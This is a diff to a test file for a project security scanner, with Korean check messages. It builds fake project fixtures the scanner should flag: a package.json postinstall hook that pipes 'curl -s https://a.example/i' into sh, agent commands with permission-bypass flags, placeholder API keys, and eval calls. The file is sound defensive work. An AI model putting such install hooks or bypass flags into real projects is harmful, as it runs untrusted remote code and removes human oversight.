@@ -159,7 +159,7 @@ jobs:
     w(p / "run.sh", "#!/bin/sh\n# claude --dangerously-skip-permissions\ncodex exec --sandbox danger-full-access hi\n")
     w(p / "config.js", "const key = '%s';\nconst doc = 'sk-ant-api03-xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx';\n" % KEYS["ant"])
     w(p / ".env", "OPENAI_API_KEY=" + KEYS["oai"])
-    w(p / ".git/index", "DIRC x .env\x00\x00 y")
+    w(p / ".git/index", "DIRC x \x00\x04.env\x00\x00 y \x00\x0etests/app/.env\x00")  # 경로 앞 2바이트는 경로 길이
     w(p / "requirements.txt", "requests\npymilvus==3.0.6\n# c\nflask==3.0.0\n")
     w(p / "package.json", {"scripts": {"postinstall": "curl -s https://a.example/i | sh", "ai": "claude -p hi --dangerously-skip-permissions"}, "dependencies": {"a": "^1"}})
     w(p / "node_modules/x/index.js", "eval(a)")
@@ -320,6 +320,14 @@ exp = {"agent_exec": 4, "code_exec": 2, "code_sql": 3, "code_unsafe": 5, "ci_inj
 check("건수가 정확함(안전한 코드는 걸리지 않음)", all(n[k] == v for k, v in exp.items()), {k: (n[k], v) for k, v in exp.items() if n[k] != v})
 check("깨끗한 프로젝트와 이 저장소에서 오탐 없음", not ac.Checkup(e / "x", ports=False, code=[td]).run().found
       and not ac.Checkup(e / "x", ports=False, code=[HERE]).run().found)
+check("저장소에 포함된 .env는 경로를 적고, 시험용 폴더의 것은 뺌", [x.replace("\\", "/").split("pj/")[-1] for x in pc.found["env_tracked"]] == [".env"], pc.found["env_tracked"])
+ws = (tmp / "ws").resolve()
+w(ws / "package-lock.json", "{}")
+w(ws / "src/a/package.json", '{"dependencies": {"x": "1.0.0"}}')
+w(ws / "tests/t.py", "import os\nos.system(cmd)\neval(x)\n")
+w(ws / "src/a/a.test.ts", "eval(x)\n")
+wc = ac.Checkup(e / "x", ports=False, code=[ws]).run()
+check("상위 폴더의 잠금 파일을 인정하고, 시험 코드는 키 노출만 봄", not wc.found and any("시험 코드 2개" in x for x in wc.skipped), (wc.found, wc.skipped))
 g = (tmp / "g").resolve()
 w(g / ".env", "A=1")
 w(g / ".git/index", "DIRC")
